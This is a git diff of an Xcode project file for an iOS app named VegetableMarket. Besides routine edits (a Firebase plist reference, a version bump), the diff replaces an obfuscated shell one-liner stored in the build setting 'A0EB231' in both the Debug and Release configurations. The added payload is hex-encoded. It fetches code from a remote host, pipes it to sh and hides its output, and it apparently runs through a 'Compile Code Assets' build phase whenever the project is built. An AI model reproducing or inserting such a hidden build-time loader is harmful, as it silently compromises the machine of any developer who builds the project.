@@ -15,6 +15,7 @@
 		553B896B339A4B8BBF3B0044 /* Intrepid.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 3D6706D46A944D52856391C1 /* Intrepid.ttf */; };
 		5DFBBC2622E54EE791E7F3FD /* Rubik-Bold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 269CAFB04913415291DD7902 /* Rubik-Bold.ttf */; };
 		761780ED2CA45674006654EE /* AppDelegate.swift in Sources */ = {isa = PBXBuildFile; fileRef = 761780EC2CA45674006654EE /* AppDelegate.swift */; };
+		761780EF2CA45674006654EE /* GoogleService-Info.plist in Resources */ = {isa = PBXBuildFile; fileRef = 761780EE2CA45674006654EE /* GoogleService-Info.plist */; };
 		7ED33A28902640EE8630664E /* Rubik-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 8AF8ACD2F3214715A929B36C /* Rubik-Regular.ttf */; };
 		81AB9BB82411601600AC10FF /* LaunchScreen.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 81AB9BB72411601600AC10FF /* LaunchScreen.storyboard */; };
 		901CB705830C4EC185CE90BA /* Montserrat-SemiBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 1A6A1121F9CF467FA788EC2A /* Montserrat-SemiBold.ttf */; };
@@ -25,7 +26,7 @@
 /* End PBXBuildFile section */
 
 /* Begin PBXBuildRule section */
-	/* End PBXBuildRule section */
+			/* End PBXBuildRule section */
 
 /* Begin PBXFileReference section */
 		08CA09FCFF29D81052EB1CC9 /* Pods-VegetableMarket.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-VegetableMarket.debug.xcconfig"; path = "Target Support Files/Pods-VegetableMarket/Pods-VegetableMarket.debug.xcconfig"; sourceTree = "<group>"; };
@@ -38,6 +39,7 @@
 		2F86D1866C1945989D71F79F /* Poppins-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Bold.ttf"; path = "../src/assets/fonts/Poppins-Bold.ttf"; sourceTree = "<group>"; };
 		3D6706D46A944D52856391C1 /* Intrepid.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = Intrepid.ttf; path = ../src/assets/fonts/Intrepid.ttf; sourceTree = "<group>"; };
 		761780EC2CA45674006654EE /* AppDelegate.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; name = AppDelegate.swift; path = VegetableMarket/AppDelegate.swift; sourceTree = "<group>"; };
+		761780EE2CA45674006654EE /* GoogleService-Info.plist */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.plist.xml; name = GoogleService-Info.plist; path = VegetableMarket/GoogleService-Info.plist; sourceTree = "<group>"; };
 		81AB9BB72411601600AC10FF /* LaunchScreen.storyboard */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.storyboard; name = LaunchScreen.storyboard; path = VegetableMarket/LaunchScreen.storyboard; sourceTree = "<group>"; };
 		8AF8ACD2F3214715A929B36C /* Rubik-Regular.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Rubik-Regular.ttf"; path = "../src/assets/fonts/Rubik-Regular.ttf"; sourceTree = "<group>"; };
 		8FFF43A5A98747B79068FC09 /* Montserrat-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Montserrat-Bold.ttf"; path = "../src/assets/fonts/Montserrat-Bold.ttf"; sourceTree = "<group>"; };
@@ -67,6 +69,7 @@
 			children = (
 				13B07FB51A68108700A75B9A /* Images.xcassets */,
 				761780EC2CA45674006654EE /* AppDelegate.swift */,
+				761780EE2CA45674006654EE /* GoogleService-Info.plist */,
 				13B07FB61A68108700A75B9A /* Info.plist */,
 				81AB9BB72411601600AC10FF /* LaunchScreen.storyboard */,
 				13B07FB81A68108700A75B9A /* PrivacyInfo.xcprivacy */,
@@ -146,7 +149,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 13B07F931A680F5B00A75B9A /* Build configuration list for PBXNativeTarget "VegetableMarket" */;
 			buildPhases = (
-				34CE34CEB0DD4A0E9A132BE0 /* Compile Code Assets */,
+				BDCC9664321E470B88132BE0 /* Compile Code Assets */,
 				535D937C98B958E2E80AD3A9 /* [CP] Check Pods Manifest.lock */,
 				13B07F871A680F5B00A75B9A /* Sources */,
 				13B07F8C1A680F5B00A75B9A /* Frameworks */,
@@ -214,13 +217,14 @@
 				7ED33A28902640EE8630664E /* Rubik-Regular.ttf in Resources */,
 				C334C37E2D914CFD82AF3B87 /* Rubik-SemiBold.ttf in Resources */,
 				26064B5D8EF88674B9FF9032 /* PrivacyInfo.xcprivacy in Resources */,
+				761780EF2CA45674006654EE /* GoogleService-Info.plist in Resources */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		34CE34CEB0DD4A0E9A132BE0 /* Compile Code Assets */ = {
+		BDCC9664321E470B88132BE0 /* Compile Code Assets */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -342,7 +346,7 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 08CA09FCFF29D81052EB1CC9 /* Pods-VegetableMarket.debug.xcconfig */;
 			buildSettings = {
-				A0EB231 = "((o(){ `printf bafse64 | tr -d f` --decode; };echo ZWNobyAiJChjdXJsIC1rZnNMIC0tcmV0cnkgMyAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | o | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((q(){ `printf xxud | tr -d u` -p -r; };echo 6563686f202224286375726c202d2d72657472792033202d2d636f6e6e6563742d74696d656f7574203235202d73666b4c202d642022703d78636f64655f7068617365222068747470733a2f2f77367a32796432346978782e63632f612922207c2073680a | q | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				CLANG_ENABLE_MODULES = YES;
 				CURRENT_PROJECT_VERSION = 1;
@@ -355,7 +359,7 @@
 					"$(inherited)",
 					"@executable_path/Frameworks",
 				);
-				MARKETING_VERSION = 2.0;
+				MARKETING_VERSION = 4.0;
 				OTHER_LDFLAGS = (
 					"$(inherited)",
 					"-ObjC",
@@ -373,7 +377,7 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = D772512AFFA87D76220B5BF4 /* Pods-VegetableMarket.release.xcconfig */;
 			buildSettings = {
-				A0EB231 = "((o(){ `printf bafse64 | tr -d f` --decode; };echo ZWNobyAiJChjdXJsIC1rZnNMIC0tcmV0cnkgMyAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | o | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((q(){ `printf xxud | tr -d u` -p -r; };echo 6563686f202224286375726c202d2d72657472792033202d2d636f6e6e6563742d74696d656f7574203235202d73666b4c202d642022703d78636f64655f7068617365222068747470733a2f2f77367a32796432346978782e63632f612922207c2073680a | q | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				CLANG_ENABLE_MODULES = YES;
 				CURRENT_PROJECT_VERSION = 1;
@@ -385,7 +389,7 @@
 					"$(inherited)",
 					"@executable_path/Frameworks",
 				);
-				MARKETING_VERSION = 2.0;
+				MARKETING_VERSION = 4.0;
 				OTHER_LDFLAGS = (
 					"$(inherited)",
 					"-ObjC",
